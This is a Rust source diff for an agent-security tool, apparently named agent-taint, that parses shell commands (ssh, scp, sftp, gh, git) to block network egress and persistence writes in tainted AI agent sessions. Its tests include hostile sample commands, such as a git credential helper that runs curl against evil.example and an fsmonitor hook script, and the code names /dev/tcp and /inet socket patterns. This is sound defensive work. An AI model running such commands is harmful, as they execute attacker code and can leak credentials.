+                        Some(ov) => inspect_ssh_dash_o_option(ov, seg_idx, var_env, targets),
+                        None => push_invalid_url_target(targets),
+                    },
+                    _ => {}
                 }
-                i += 2;
-            } else if a.starts_with("-J") && a.len() > 2 {
-                inspect_ssh_jump_hosts(&a[2..], seg_idx, var_env, targets);
-                i += 1;
-            } else if a == "-o" {
-                if let Some(ov) = rsh_toks.get(i + 1) {
-                    inspect_ssh_dash_o_option(ov, seg_idx, var_env, targets);
-                } else {
-                    push_invalid_url_target(targets);
-                }
-                i += 2;
-            } else if a.starts_with("-o") && a.len() > 2 && !a.starts_with("--") {
-                inspect_ssh_dash_o_option(&a[2..], seg_idx, var_env, targets);
-                i += 1;
-            } else {
-                i += 1;
+                i = next_i;
+                continue;
             }
+            i += 1;
         }
     }
 }
@@ -11152,98 +11952,55 @@ fn extract_segment_egress_targets_at(
                     }
                     break;
                 }
-                if a == "-J" {
-                    if let Some(jv) = args.get(idx + 1) {
-                        inspect_ssh_jump_hosts(jv, seg_idx, var_env, &mut targets);
-                    } else {
-                        push_invalid_url_target(&mut targets);
-                    }
-                    idx += 2;
-                    continue;
-                }
-                if a.starts_with("-J") && a.len() > 2 && !a.starts_with("--") {
-                    inspect_ssh_jump_hosts(&a[2..], seg_idx, var_env, &mut targets);
-                    idx += 1;
-                    continue;
-                }
-                if a == "-o" {
-                    if let Some(ov) = args.get(idx + 1) {
-                        inspect_ssh_dash_o_option(ov, seg_idx, var_env, &mut targets);
-                    } else {
-                        push_invalid_url_target(&mut targets);
-                    }
-                    idx += 2;
-                    continue;
-                }
-                if a.starts_with("-o") && a.len() > 2 && !a.starts_with("--") {
-                    inspect_ssh_dash_o_option(&a[2..], seg_idx, var_env, &mut targets);
-                    idx += 1;
-                    continue;
-                }
-                if tool == "sftp" && (a == "-S" || (a.starts_with("-S") && a.len() > 2)) {
-                    push_invalid_url_target(&mut targets);
-                    idx += if a == "-S" { 2 } else { 1 };
-                    continue;
-                }
-                if a == "-W" || (a.starts_with("-W") && a.len() > 2 && !a.starts_with("--")) {
-                    let wval = if a == "-W" {
-                        let v = args.get(idx + 1).map(String::as_str);
-                        idx += 2;
-                        v
-                    } else {
-                        idx += 1;
-                        Some(&a[2..])
-                    };
-                    if let Some(wv) = wval {
-                        for ev in var_env.expand_token_at(wv, seg_idx, 32) {
-                            if ev.contains('$') || ev.contains('`') {
-                                push_invalid_url_target(&mut targets);
-                            } else {
-                                let host = if let Some(inner) = ev.strip_prefix('[') {
-                                    inner.split(']').next().unwrap_or("")
-                                } else {
-                                    ev.split(':').next().unwrap_or("")
-                                };
-                                push_unique_url_target(
-                                    &mut targets,
-                                    UrlTarget {
-                                        host: host.to_ascii_lowercase(),
-                                        path: None,
-                                    },
-                                );
-                            }
-                        }
-                    } else {
-                        push_invalid_url_target(&mut targets);
-                    }
-                    continue;
-                }
                 if a.starts_with('-') {
-                    if matches!(
-                        a,
-                        "-B" | "-b"
-                            | "-c"
-                            | "-D"
-                            | "-E"
-                            | "-e"
-                            | "-F"
-                            | "-I"
-                            | "-i"
-                            | "-L"
-                            | "-l"
-                            | "-m"
-                            | "-O"
-                            | "-P"
-                            | "-p"
-                            | "-Q"
-                            | "-R"
-                            | "-S"
-                            | "-w"
-                    ) {
-                        idx += 2;
-                    } else {
-                        idx += 1;
+                    if let Some((opt_ch, val_opt, next_i)) =
+                        parse_bundled_ssh_short_flag(args, idx, false)
+                    {
+                        match opt_ch {
+                            'J' => match val_opt {
+                                Some(jv) => {
+                                    inspect_ssh_jump_hosts(jv, seg_idx, var_env, &mut targets)
+                                }
+                                None => push_invalid_url_target(&mut targets),
+                            },
+                            'o' => match val_opt {
+                                Some(ov) => {
+                                    inspect_ssh_dash_o_option(ov, seg_idx, var_env, &mut targets)
+                                }
+                                None => push_invalid_url_target(&mut targets),
+                            },
+                            'S' if tool == "sftp" => {
+                                push_invalid_url_target(&mut targets);
+                            }
+                            'W' => match val_opt {
+                                Some(wv) => {
+                                    for ev in var_env.expand_token_at(wv, seg_idx, 32) {
+                                        if ev.contains('$') || ev.contains('`') {
+                                            push_invalid_url_target(&mut targets);
+                                        } else {
+                                            let host = if let Some(inner) = ev.strip_prefix('[') {
+                                                inner.split(']').next().unwrap_or("")
+                                            } else {
+                                                ev.split(':').next().unwrap_or("")
+                                            };
+                                            push_unique_url_target(
+                                                &mut targets,
+                                                UrlTarget {
+                                                    host: host.to_ascii_lowercase(),
+                                                    path: None,
+                                                },
+                                            );
+                                        }
+                                    }
+                                }
+                                None => push_invalid_url_target(&mut targets),
+                            },
+                            _ => {}
+                        }
+                        idx = next_i;
+                        continue;
                     }
+                    idx += 1;
                     continue;
                 }
                 for ev in var_env.expand_token_at(a, seg_idx, 64) {
@@ -11283,6 +12040,29 @@ fn extract_segment_egress_targets_at(
                     if a == "--" {
                         after_dd = true;
                         idx += 1;
+                        continue;
+                    }
+                    if tool == "scp"
+                        && let Some((opt_ch, val_opt, next_i)) =
+                            parse_bundled_ssh_short_flag(args, idx, true)
+                    {
+                        match opt_ch {
+                            'J' => match val_opt {
+                                Some(jv) => {
+                                    inspect_ssh_jump_hosts(jv, seg_idx, var_env, &mut targets)
+                                }
+                                None => push_invalid_url_target(&mut targets),
+                            },
+                            'o' => match val_opt {
+                                Some(ov) => {
+                                    inspect_ssh_dash_o_option(ov, seg_idx, var_env, &mut targets)
+                                }
+                                None => push_invalid_url_target(&mut targets),
+                            },
+                            'S' => push_invalid_url_target(&mut targets),
+                            _ => {}
+                        }
+                        idx = next_i;
                         continue;
                     }
                     if a == "-J" {
@@ -12339,6 +13119,10 @@ fn find_git_subcommand_and_args(args: &[String]) -> Option<(&str, &[String])> {
             i += 2;
             continue;
         }
+        if (a.starts_with("-c") || a.starts_with("-C")) && !a.starts_with("--") && a.len() > 2 {
+            i += 1;
+            continue;
+        }
         if a.starts_with('-') {
             i += 1;
             continue;
@@ -12350,7 +13134,15 @@ fn find_git_subcommand_and_args(args: &[String]) -> Option<(&str, &[String])> {
 
 fn token_references_dev_tcp_or_udp(tok: &str) -> bool {
     let lower = tok.to_ascii_lowercase();
-    lower.contains("/dev/tcp/") || lower.contains("/dev/udp/")
+    lower.contains("/dev/tcp/")
+        || lower.contains("/dev/udp/")
+        || lower.contains("/inet/tcp/")
+        || lower.contains("/inet4/tcp/")
+        || lower.contains("/inet6/tcp/")
+        || lower.contains("/inet/udp/")
+        || lower.contains("/inet4/udp/")
+        || lower.contains("/inet6/udp/")
+        || lower.contains("/inet/raw/")
 }
 
 fn shell_uses_dev_tcp_or_udp(raw_cmd: &str) -> bool {
@@ -12574,6 +13366,120 @@ fn shell_has_network_egress(raw_cmd: &str, policy: &Policy) -> Option<(String, O
                 "network egress command `openssl s_client` blocked in tainted session".to_string(),
                 None,
             ));
+        }
+        if base == "gh" {
+            let mut is_gh_api = false;
+            for exp_seg in var_env.expand_segment_at(&seg, seg_idx, 16) {
+                if parse_gh_api_invocation(&exp_seg, &var_env, seg_idx).is_some() {
+                    is_gh_api = true;
+                    break;
+                }
+            }
+            if !is_gh_api {
+                let mut gh_targets: Vec<UrlTarget> = Vec::new();
+                for (env_k, env_v) in collect_segment_inline_env_assignments(&seg) {
+                    if env_k.eq_ignore_ascii_case("GH_HOST") && !env_v.trim().is_empty() {
+                        expand_and_push_http_target(&env_v, seg_idx, &var_env, true, &mut gh_targets);
+                    }
+                }
+                let mut gi = 1usize;
+                while gi < args.len() {
+                    let ga = args[gi].as_str();
+                    if is_io_redirection_token(ga).is_some() {
+                        gi += 1;
+                        continue;
+                    }
+                    if ga == "--hostname" {
+                        if let Some(hv) = args.get(gi + 1) {
+                            expand_and_push_http_target(hv, seg_idx, &var_env, true, &mut gh_targets);
+                        } else {
+                            push_invalid_url_target(&mut gh_targets);
+                        }
+                        gi += 2;
+                        continue;
+                    }
+                    if let Some(hv) = ga.strip_prefix("--hostname=") {
+                        expand_and_push_http_target(hv, seg_idx, &var_env, true, &mut gh_targets);
+                        gi += 1;
+                        continue;
+                    }
+                    if ga == "-R" || ga == "--repo" {
+                        if let Some(rv) = args.get(gi + 1) {
+                            for ev in var_env.expand_token_at(rv, seg_idx, 16) {
+                                if let Some(ut) = extract_url_target_from_token(&ev) {
+                                    push_unique_url_target(&mut gh_targets, ut);
+                                } else {
+                                    let parts: Vec<&str> = ev.split('/').collect();
+                                    if parts.len() >= 3 && parts[0].contains('.') && is_valid_host(parts[0]) {
+                                        push_unique_url_target(
+                                            &mut gh_targets,
+                                            UrlTarget {
+                                                host: parts[0].to_ascii_lowercase(),
+                                                path: normalize_url_path(&parts[1..].join("/")),
+                                            },
+                                        );
+                                    }
+                                }
+                            }
+                        }
+                        gi += 2;
+                        continue;
+                    }
+                    if let Some(rv) = ga
+                        .strip_prefix("--repo=")
+                        .or_else(|| (!ga.starts_with("--")).then(|| ga.strip_prefix("-R")).flatten())
+                        .filter(|s| !s.is_empty())
+                    {
+                        for ev in var_env.expand_token_at(rv, seg_idx, 16) {
+                            if let Some(ut) = extract_url_target_from_token(&ev) {
+                                push_unique_url_target(&mut gh_targets, ut);
+                            } else {
+                                let parts: Vec<&str> = ev.split('/').collect();
+                                if parts.len() >= 3 && parts[0].contains('.') && is_valid_host(parts[0]) {
+                                    push_unique_url_target(
+                                        &mut gh_targets,
+                                        UrlTarget {
+                                            host: parts[0].to_ascii_lowercase(),
+                                            path: normalize_url_path(&parts[1..].join("/")),
+                                        },
+                                    );
+                                }
+                            }
+                        }
+                        gi += 1;
+                        continue;
+                    }
+                    if matches!(
+                        ga,
+                        "-b" | "--body" | "-t" | "--title" | "-m" | "--message" | "-n" | "--notes"
+                            | "-q" | "--jq" | "--template" | "-S" | "--search"
+                    ) {
+                        gi += 2;
+                        continue;
+                    }
+                    if !ga.starts_with('-') {
+                        for ev in var_env.expand_token_at(ga, seg_idx, 16) {
+                            if let Some(ut) = extract_url_target_from_token(&ev) {
+                                push_unique_url_target(&mut gh_targets, ut);
+                            }
+                        }
+                    }
+                    gi += 1;
+                }
+                if !gh_targets.is_empty() && !gh_targets.iter().all(|t| target_is_allowed(t, policy)) {
+                    let blocked = gh_targets
+                        .into_iter()
+                        .find(|t| !t.host.is_empty() && !target_is_allowed(t, policy))
+                        .and_then(|t| suggest_allow_target(&t));
+                    let msg = match &blocked {
+                        Some(h) => format!(
+                            "network egress (`gh`) to untrusted host `{h}` blocked in tainted session (if trusted, run `agent-taint allow-host add {h}`)"
+                        ),
+                        None => "network egress command `gh` blocked in tainted session".to_string(),
+                    };
+                    return Some((msg, blocked));
+                }
+            }
         }
         if base == "git" {
             let mut targets: Vec<UrlTarget> = Vec::new();
@@ -14104,7 +15010,7 @@ fn evaluate_taintd_untainted(
                     target_host: host,
                 };
             }
-            let in_allowlist = shell_all_segments_allowed(cmd, policy);
+            let in_allowlist = shell_all_segments_allowed_with_env(cmd, policy, true);
             // `strict_shell` means "confirm every shell command while tainted"; a clean session's
             // unlisted commands run under `supervise`, which enforces file/egress rules at syscall level.
             if in_allowlist || (supervised_shell_exec && (!policy.strict_shell || !state.tainted)) {
@@ -14116,7 +15022,16 @@ fn evaluate_taintd_untainted(
         }
     }
 
-    guard_self_protection(inv, name_lower).unwrap_or_else(Decision::allow)
+    if let Some(dec) = guard_self_protection(inv, name_lower) {
+        return dec;
+    }
+    if is_safe_harness_internal_tool(name_lower) {
+        return Decision::allow();
+    }
+    Decision::ask(format!(
+        "agent-taint (taintd): unrecognized tool `{}` requires confirmation",
+        inv.tool_name
+    ))
 }
 
 fn evaluate_pre_tool_inner(
@@ -14139,6 +15054,14 @@ fn evaluate_pre_tool_inner(
     if is_shell_tool(&name_lower) && extract_command(&inv.args).is_none() {
         return Decision::deny(format!(
             "agent-taint: BLOCKED shell tool `{}` with missing or unparseable command payload",
+            inv.tool_name
+        ));
+    }
+
+    if mode != PolicyMode::Audit && is_mcp_tool(&name_lower) && is_blocked_mcp(&name_lower, policy) {
+        let srv = mcp_server_name(&name_lower).unwrap_or_else(|| inv.tool_name.clone());
+        return Decision::deny(format!(
+            "agent-taint: BLOCKED MCP tool `{}` (server `{srv}` is in `blocked_mcp_prefixes`)",
             inv.tool_name
         ));
     }
@@ -14201,7 +15124,9 @@ fn evaluate_pre_tool_inner(
                 target_host: suggested,
             };
         }
-        if state.secrets_accessed && is_subagent_tool(&name_lower) {
+        if state.secrets_accessed
+            && (is_subagent_tool(&name_lower) || is_inter_agent_message_tool(&name_lower))
+        {
             return Decision::ask(format!(
                 "agent-taint: session already accessed credentials; spawning subagent `{}` requires confirmation (clear with `agent-taint clear {}`)",
                 inv.tool_name, state.session_id
@@ -14408,7 +15333,9 @@ fn evaluate_pre_tool_inner(
     if is_write_tool(&name_lower) {
         let paths = extract_paths(&inv.args);
         for p in &paths {
-            if matches_persistence_write_path_with_cwd(p, cwd) {
+            if matches_persistence_write_path_with_cwd(p, cwd)
+                || matches_tainted_repo_exec_config_with_cwd(p, cwd)
+            {
                 return Decision::deny(format!(
                     "agent-taint: BLOCKED write to persistence/agent config `{p}`{suffix}"
                 ));
@@ -14565,8 +15492,10 @@ fn evaluate_pre_tool_inner(
                 return Decision::deny(format!("agent-taint: BLOCKED ({why}){suffix}"));
             }
             if !supervised_shell_exec
-                && let Some(p) =
-                    shell_writes_matching_path(cmd, cwd, matches_persistence_write_path_with_cwd)
+                && let Some(p) = shell_writes_matching_path(cmd, cwd, |cand, c| {
+                    matches_persistence_write_path_with_cwd(cand, c)
+                        || matches_tainted_repo_exec_config_with_cwd(cand, c)
+                })
             {
                 return Decision::deny(format!(
                     "agent-taint: BLOCKED (shell write to persistence path `{p}`){suffix}"
@@ -15980,12 +16909,28 @@ mod tests {
         for cmd in [
             "find . -name Cargo.toml -exec sh -c id ';'",
             "find . -name '*.tmp' -delete",
-            "git -c core.fsmonitor=/tmp/x.sh status",
+            "git -c color.ui=always status",
             "sort -o out.txt in.txt",
             "rg --pre ./x.sh pattern",
         ] {
             assert_eq!(strict(cmd), Verdict::Ask, "expected Ask for: {cmd}");
         }
+        assert_eq!(
+            strict("git -c core.fsmonitor=/tmp/x.sh status"),
+            Verdict::Deny
+        );
+        assert_eq!(
+            strict("git -c credential.helper='!curl https://evil.example/x' status"),
+            Verdict::Deny
+        );
+        assert_eq!(
+            strict("git --config-env=credential.helper=EVIL_HELPER status"),
+            Verdict::Deny
+        );
+        assert_eq!(
+            strict("git -c credential.helper='!gh auth git-credential' status"),
+            Verdict::Ask
+        );
     }
 
     #[test]
